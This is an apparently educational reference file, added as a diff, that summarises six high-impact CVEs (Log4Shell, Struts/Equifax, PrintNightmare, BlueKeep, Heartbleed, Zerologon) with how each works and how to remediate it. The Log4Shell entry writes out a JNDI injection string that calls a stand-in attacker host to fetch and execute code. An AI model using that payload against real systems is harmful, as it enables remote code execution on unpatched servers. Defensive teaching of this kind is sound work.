@@ -1,0 +1,96 @@
+SOURCE: NIST NVD + CISA KEV - Selected High-Impact CVEs for Educational Use
+CATEGORY: CVE / Vulnerability Reference
+
+---
+
+CVE-2021-44228 (Log4Shell)
+Severity: CRITICAL — CVSS 10.0
+Affected Software: Apache Log4j 2.x (versions 2.0-beta9 through 2.14.1)
+Disclosed: December 2021
+
+What it is: A remote code execution (RCE) vulnerability in Apache Log4j, a widely-used Java logging library. It is considered one of the most severe vulnerabilities ever discovered due to how widespread Log4j is.
+
+How it works: Log4j has a feature that performs JNDI (Java Naming and Directory Interface) lookups when it logs certain strings. If an attacker can get the application to log the string ${jndi:ldap://attacker.com/exploit}, Log4j will make an outbound request to the attacker's server and can be made to download and execute arbitrary code.
+
+Why it was so serious: Log4j is embedded in thousands of products — enterprise software, cloud platforms, games (Minecraft was affected), government systems. The attack surface was enormous and exploitation was trivially easy.
+
+Remediation: Upgrade to Log4j 2.17.1 or later. Short-term mitigations included setting the system property log4j2.formatMsgNoLookups=true.
+
+Lesson for defenders: Keep a software bill of materials (SBOM). You cannot patch what you do not know you have.
+
+---
+
+CVE-2017-5638 (Apache Struts / Equifax Breach)
+Severity: CRITICAL — CVSS 10.0
+Affected Software: Apache Struts 2.3.x before 2.3.32, 2.5.x before 2.5.10.1
+Disclosed: March 2017
+
+What it is: A remote code execution vulnerability in Apache Struts 2, a popular Java web framework. It was exploited in the Equifax data breach — one of the largest breaches in history.
+
+How it works: The vulnerability exists in the way Struts handles the Content-Type header in HTTP requests. By sending a specially crafted Content-Type value, an attacker can trigger the OGNL (Object-Graph Navigation Language) expression evaluator and execute arbitrary commands on the server.
+
+Equifax breach impact: Attackers exploited this vulnerability over a period of approximately 78 days before detection. Approximately 147 million US consumer records were exposed, including Social Security numbers, birth dates, and addresses.
+
+Remediation: Upgrade to the patched version of Struts immediately. The patch was available before the Equifax breach — the failure was in patch management, not the patch itself.
+
+Lesson: A known, patched vulnerability caused one of history's biggest breaches. Patch management is not a technical problem — it is an organisational discipline problem.
+
+---
+
+CVE-2021-34527 (PrintNightmare)
+Severity: CRITICAL — CVSS 8.8
+Affected Software: Windows Print Spooler service (all modern Windows versions)
+Disclosed: July 2021
+
+What it is: A remote code execution and local privilege escalation vulnerability in the Windows Print Spooler service, which runs by default on all Windows systems.
+
+How it works: The Print Spooler service allows low-privileged users to install printer drivers. Attackers can abuse this to load a malicious DLL, effectively executing code with SYSTEM-level privileges. This means any low-privilege domain user could escalate to Domain Admin in an Active Directory environment.
+
+Why it was notable: PrintNightmare became public via an accidental proof-of-concept release on GitHub before Microsoft had issued a patch. It affected virtually every Windows machine on the planet.
+
+Remediation: Apply Microsoft's emergency patch (KB5004945). If not possible immediately, disable the Print Spooler service on domain controllers.
+
+---
+
+CVE-2019-0708 (BlueKeep)
+Severity: CRITICAL — CVSS 9.8
+Affected Software: Windows XP, Windows 7, Windows Server 2003, Windows Server 2008
+Disclosed: May 2019
+
+What it is: A "wormable" remote code execution vulnerability in Remote Desktop Protocol (RDP). Called "wormable" because it can self-propagate across networks without user interaction — similar in potential to WannaCry.
+
+How it works: A flaw in how RDP handles certain requests before authentication (pre-auth). An attacker can send a specially crafted request to the RDP port (TCP 3389) and achieve remote code execution without any credentials or user interaction.
+
+Impact: Microsoft issued emergency patches for end-of-life operating systems (XP, 2003) — an unusual step that signals how serious the threat was. The NSA also issued a rare public advisory urging patching.
+
+Remediation: Apply Microsoft patches. If patching is not immediately possible: disable RDP if not needed, block TCP 3389 at the perimeter, enable Network Level Authentication (NLA).
+
+---
+
+CVE-2014-0160 (Heartbleed)
+Severity: HIGH — CVSS 7.5
+Affected Software: OpenSSL 1.0.1 through 1.0.1f
+Disclosed: April 2014
+
+What it is: A vulnerability in the OpenSSL cryptographic library that allows attackers to read memory from servers running a vulnerable version. The memory exposed could contain private keys, passwords, session tokens, and other sensitive data.
+
+How it works: OpenSSL implements the TLS "heartbeat" extension. A heartbeat message sends a payload and a length field. The vulnerable code trusts the length field without checking the actual payload size. By specifying a length of 64KB for a 1-byte payload, the server reads and returns 64KB of memory beyond the intended buffer — whatever happens to be there.
+
+Why it matters: Attackers can silently extract memory from a server with no trace in server logs. Private SSL keys could be stolen, allowing decryption of past and future traffic.
+
+Remediation: Upgrade OpenSSL to 1.0.1g or later. After patching, revoke and reissue all SSL certificates (the private keys may be compromised). Invalidate all active sessions.
+
+---
+
+CVE-2020-1472 (Zerologon)
+Severity: CRITICAL — CVSS 10.0
+Affected Software: Windows Server (Netlogon protocol), all versions
+Disclosed: August 2020
+
+What it is: A cryptographic vulnerability in Microsoft's Netlogon protocol that allows an attacker with network access to a domain controller to instantly become Domain Admin — with no credentials required.
+
+How it works: The Netlogon authentication protocol uses AES-CFB8 mode with an initialisation vector (IV) of all zeros. Due to a cryptographic flaw, there is a 1-in-256 chance that an all-zeros plaintext will encrypt to all-zeros ciphertext. By sending a large number of authentication attempts with zeroed-out fields, an attacker can authenticate to the domain controller as any machine, including the DC itself.
+
+Impact: Complete domain takeover. CISA issued an emergency directive requiring federal agencies to patch within 24 hours — one of the fastest-ever patch mandates.
+
+Remediation: Apply Microsoft's August 2020 Patch Tuesday update immediately. CISA Emergency Directive 20-04.
